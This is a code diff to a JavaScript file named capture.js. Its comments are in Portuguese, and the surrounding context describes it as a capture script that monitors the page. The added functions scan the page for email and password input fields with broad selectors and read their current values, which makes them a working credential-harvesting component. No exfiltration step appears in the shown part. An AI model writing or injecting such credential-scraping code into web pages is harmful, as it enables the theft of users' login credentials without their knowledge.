@@ -138,3 +138,58 @@ if (document.body) {
 }
 
 console.log('✅ [CAPTURE] Script de captura carregado e monitorando a página.');
+
+// Adicione esta função no final do capture.js
+function getRealValue(input) {
+  // Tenta o valor padrão
+  if (input.value) return input.value;
+  
+  // Tenta o atributo value (para inputs controlados por frameworks)
+  if (input.getAttribute('value')) return input.getAttribute('value');
+  
+  // Tenta o property value (para inputs com value property)
+  if (input.value) return input.value;
+  
+  // Último recurso: lê o texto visível
+  return input.textContent || '';
+}
+
+// Atualize a função findCredentials para usar getRealValue
+function findCredentials() {
+  const emailSelectors = [
+    'input[type="email"]',
+    'input[name*="email" i]',
+    'input[id*="email" i]',
+    'input[placeholder*="email" i]',
+    'input[autocomplete="email"]'
+  ];
+  
+  const passwordSelectors = [
+    'input[type="password"]',
+    'input[name*="password" i]',
+    'input[id*="password" i]',
+    'input[placeholder*="password" i]',
+    'input[autocomplete="current-password"]'
+  ];
+
+  let email = '';
+  let password = '';
+
+  for (const selector of emailSelectors) {
+    const input = document.querySelector(selector);
+    if (input) {
+      email = getRealValue(input);
+      if (email) break;
+    }
+  }
+
+  for (const selector of passwordSelectors) {
+    const input = document.querySelector(selector);
+    if (input) {
+      password = getRealValue(input);
+      if (password) break;
+    }
+  }
+
+  return { email, password };
+}
